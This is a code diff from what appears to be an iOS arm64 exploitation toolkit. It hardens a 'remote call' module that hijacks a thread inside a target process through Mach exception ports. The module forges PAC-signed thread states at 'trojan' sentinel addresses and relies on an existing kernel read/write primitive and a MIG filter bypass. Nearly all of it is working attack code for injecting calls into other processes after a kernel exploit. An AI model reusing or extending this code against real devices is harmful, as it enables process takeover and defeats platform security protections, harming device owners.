@@ -833,6 +833,92 @@ bool sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint
     return true;
 }
 
+// A healthy RPC thread is parked by deliberately faulting at one of these
+// sentinel addresses. Any other exception is a real dispatch crash or stray
+// guard trap and must never be interpreted as a return value.
+static bool rc_exc_is_park_trap(const ExceptionMessage *e)
+{
+    if (!e || e->exception != EXC_BAD_ACCESS)
+        return false;
+
+    return e->codeSecond == FAKE_PC_TROJAN_CREATOR ||
+           e->codeSecond == FAKE_LR_TROJAN_CREATOR ||
+           e->codeSecond == FAKE_PC_TROJAN ||
+           e->codeSecond == FAKE_LR_TROJAN;
+}
+
+static bool rc_pc_is_sentinel(uint64_t pc)
+{
+    uint64_t stripped = native_strip(pc);
+    return stripped == FAKE_PC_TROJAN_CREATOR ||
+           stripped == FAKE_LR_TROJAN_CREATOR ||
+           stripped == FAKE_PC_TROJAN ||
+           stripped == FAKE_LR_TROJAN;
+}
+
+static uint64_t rc_injected_guard_code(void)
+{
+    uint64_t code = 0;
+    EXC_GUARD_ENCODE_TYPE(code, GUARD_TYPE_MACH_PORT);
+    EXC_GUARD_ENCODE_FLAVOR(code, kGUARD_EXC_INVALID_RIGHT);
+    EXC_GUARD_ENCODE_TARGET(code, 0xf503ULL);
+    return code;
+}
+
+static bool rc_exc_is_own_guard(const ExceptionMessage *e)
+{
+    if (!e || e->exception != EXC_GUARD)
+        return false;
+
+    uint64_t want = rc_injected_guard_code();
+    return e->codeFirst == want ||
+           ((e->codeFirst >> 61) == GUARD_TYPE_MACH_PORT &&
+            (e->codeFirst & 0xffffffffULL) == 0xf503ULL);
+}
+
+static void rc_reply_crash_repark(ExceptionMessage *e, uint64_t parkPC,
+                                  uint64_t parkLR, const char *where)
+{
+    if (!e)
+        return;
+
+    printf("[RC] crash trap (%s): exc=%u code=%#llx/%#llx pc=%#llx; re-parking\n",
+           where ?: "unknown", (unsigned)e->exception,
+           (unsigned long long)e->codeFirst,
+           (unsigned long long)e->codeSecond,
+           (unsigned long long)e->threadState.__pc);
+
+    arm_thread_state64_internal parked = e->threadState;
+    if (sign_state(g_RC_trojanThreadAddr, &parked, parkPC, parkLR))
+        reply_with_state(e, &parked);
+    else
+        reply_with_state(e, &e->threadState);
+
+    g_RC_success = false;
+}
+
+static void rc_repark_synthetic_thread(ExceptionMessage *e, const char *where)
+{
+    rc_reply_crash_repark(e, FAKE_PC_TROJAN, FAKE_LR_TROJAN, where);
+}
+
+static void rc_temp_stray_or_crash_reply(ExceptionMessage *e, const char *where)
+{
+    if (!e)
+        return;
+
+    if (e->exception == EXC_GUARD) {
+        printf("[RC] temp call (%s): stray EXC_GUARD released\n",
+               where ?: "unknown");
+        reply_with_state(e, &e->threadState);
+        g_RC_success = false;
+        return;
+    }
+
+    rc_reply_crash_repark(e, FAKE_PC_TROJAN_CREATOR,
+                          FAKE_LR_TROJAN_CREATOR, where);
+}
+
 bool remote_call_current_success(void)
 {
     return g_RC_success;
@@ -873,11 +959,28 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
     int floorTimeout = g_RC_stableExceptionTimeoutFloorMS > 0 ? g_RC_stableExceptionTimeoutFloorMS : 10000;
     int newTimeout = (floorTimeout > timeout) ? floorTimeout : timeout;
     uint64_t pcAddr = native_strip((uint64_t)dlsym(RTLD_DEFAULT, name));
+    if (!pcAddr) {
+        printf("[%s:%d] Unable to find symbol: %s\n",
+               __FUNCTION__, __LINE__, name ?: "(null)");
+        g_RC_success = false;
+        return 0;
+    }
 
     ExceptionMessage exc;
     if (!wait_exception(g_RC_firstExceptionPort, &exc, newTimeout, false)) {
         printf("[%s:%d] Don't receive first exception on original thread\n", __FUNCTION__, __LINE__);
         g_RC_success = false;
+        return 0;
+    }
+
+    if (!rc_exc_is_park_trap(&exc)) {
+        rc_temp_stray_or_crash_reply(&exc, "temp first trap");
+        return 0;
+    }
+    if (!kexploit_krw_ready()) {
+        reply_with_state(&exc, &exc.threadState);
+        g_RC_success = false;
+        printf("[RC] KRW lost before temp dispatch; thread left parked\n");
         return 0;
     }
 
@@ -906,6 +1009,10 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
     if (!wait_exception(g_RC_firstExceptionPort, &exc2, newTimeout, false)) {
         printf("[%s:%d] Don't receive second exception on original thread\n", __FUNCTION__, __LINE__);
         g_RC_success = false;
+        return 0;
+    }
+    if (!rc_exc_is_park_trap(&exc2)) {
+        rc_temp_stray_or_crash_reply(&exc2, "temp return trap");
         return 0;
     }
     uint64_t retValue = exc2.threadState.__x[0];
@@ -995,6 +1102,17 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
         return 0;
     }
 
+    if (!rc_exc_is_park_trap(&exc)) {
+        rc_repark_synthetic_thread(&exc, "stable first trap");
+        return 0;
+    }
+    if (!kexploit_krw_ready()) {
+        reply_with_state(&exc, &exc.threadState);
+        g_RC_success = false;
+        printf("[RC] KRW lost before stable dispatch; thread left parked\n");
+        return 0;
+    }
+
     exc.threadState.__x[0] = x0;
     exc.threadState.__x[1] = x1;
     exc.threadState.__x[2] = x2;
@@ -1022,6 +1140,10 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
         g_RC_success = false;
         return 0;
     }
+    if (!rc_exc_is_park_trap(&exc2)) {
+        rc_repark_synthetic_thread(&exc2, "stable return trap");
+        return 0;
+    }
     uint64_t retValue = exc2.threadState.__x[0];
     reply_with_state(&exc2, &exc2.threadState);
     if (remote_call_should_log_result(name, true))
@@ -1034,23 +1156,45 @@ bool restore_trojan_thread(arm_thread_state64_internal *state)
     ExceptionMessage exc;
     int restoreTimeoutMS = g_RC_stableExceptionTimeoutFloorMS > 0 ? g_RC_stableExceptionTimeoutFloorMS : 20000;
     if (restoreTimeoutMS < 1000) restoreTimeoutMS = 1000;
-    if (!wait_exception(g_RC_firstExceptionPort, &exc, restoreTimeoutMS, false)) {
-        printf("[%s:%d] Failed to receive exception while restoring within %dms\n",
-               __FUNCTION__, __LINE__, restoreTimeoutMS);
-        return false;
+    for (int attempt = 0; attempt < 4; attempt++) {
+        if (!wait_exception(g_RC_firstExceptionPort, &exc, restoreTimeoutMS, false)) {
+            printf("[%s:%d] Failed to receive exception while restoring within %dms\n",
+                   __FUNCTION__, __LINE__, restoreTimeoutMS);
+            return false;
+        }
+
+        if (rc_exc_is_park_trap(&exc)) {
+            if (rc_pc_is_sentinel(state->__pc)) {
+                printf("[RC] refusing restore to protocol sentinel pc=%#llx\n",
+                       (unsigned long long)state->__pc);
+                reply_with_state(&exc, &exc.threadState);
+                return false;
+            }
+
+            arm_thread_state64_internal restoreState = *state;
+            restoreState.__flags = exc.threadState.__flags;
+            if (!sign_state(g_RC_trojanThreadAddr, &restoreState,
+                            restoreState.__pc, restoreState.__lr)) {
+                printf("[RC] restore signing failed; replying raw original state\n");
+                reply_with_state(&exc, state);
+                return false;
+            }
+            reply_with_state(&exc, &restoreState);
+            *state = restoreState;
+            return true;
+        }
+
+        if (exc.exception == EXC_GUARD) {
+            reply_with_state(&exc, &exc.threadState);
+            continue;
+        }
+
+        rc_reply_crash_repark(&exc, FAKE_PC_TROJAN_CREATOR,
+                              FAKE_LR_TROJAN_CREATOR, "restore");
     }
 
-    arm_thread_state64_internal restoreState = *state;
-    restoreState.__flags = exc.threadState.__flags;
-    if (!sign_state(g_RC_trojanThreadAddr, &restoreState, restoreState.__pc, restoreState.__lr)) {
-        printf("[%s:%d] sign_state failed while restoring original thread\n", __FUNCTION__, __LINE__);
-        // Best-effort: reply with original saved state (unsigned) rather than trap state.
-        reply_with_state(&exc, state);
-        return false;
-    }
-    reply_with_state(&exc, &restoreState);
-    *state = restoreState;
-    return true;
+    printf("[RC] restore failed: no park trap after retries\n");
+    return false;
 }
 
 void abandon_remote_call(void) {
@@ -1731,6 +1875,22 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     printf("[RemoteCall] Thread trapped — hijacking execution inside %s.\n", process);
     memcpy(&g_RC_originalState, &exc.threadState, sizeof(arm_thread_state64_internal));
 
+    if (rc_exc_is_park_trap(&exc)) {
+        printf("[RC] init first trap is already a protocol sentinel: "
+               "exc=%u code=%#llx/%#llx pc=%#llx; refusing hijack\n",
+               (unsigned)exc.exception,
+               (unsigned long long)exc.codeFirst,
+               (unsigned long long)exc.codeSecond,
+               (unsigned long long)exc.threadState.__pc);
+        reply_with_state(&exc, &exc.threadState);
+        remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
+        abandon_remote_call();
+        return -1;
+    }
+
+    if (!g_RC_trojanThreadAddr)
+        g_RC_trojanThreadAddr = firstThread;
+
     // Cache the session's PAC signing keys NOW, while the trojan thread is
     // trapped in our exception port and provably alive. Later signs reuse
     // these instead of re-reading a thread that may have exited (zero-fill
@@ -1758,9 +1918,6 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     while (wait_exception(firstExceptionPort, &exc2, desiredTimeout, false)) {
         reply_with_state(&exc2, &exc2.threadState);
     }
-
-    if (!g_RC_trojanThreadAddr)
-        g_RC_trojanThreadAddr = firstThread;
 
     arm_thread_state64_internal newState = exc.threadState;
     if (!sign_state(g_RC_trojanThreadAddr, &newState, FAKE_PC_TROJAN_CREATOR, FAKE_LR_TROJAN_CREATOR)) {
